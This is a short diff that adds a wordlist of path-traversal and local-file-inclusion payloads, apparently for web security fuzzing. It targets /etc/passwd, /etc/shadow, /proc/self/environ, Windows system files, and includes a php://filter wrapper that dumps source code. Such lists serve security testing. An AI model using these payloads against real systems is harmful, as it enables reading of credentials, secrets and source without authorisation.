@@ -1,0 +1,8 @@
+../../../../etc/passwd
+../../../../windows/win.ini
+php://filter/convert.base64-encode/resource=index.php
+../../../../boot.ini
+../../../../etc/shadow
+../../../../etc/group
+../../../../etc/hosts
+../../../../proc/self/environ
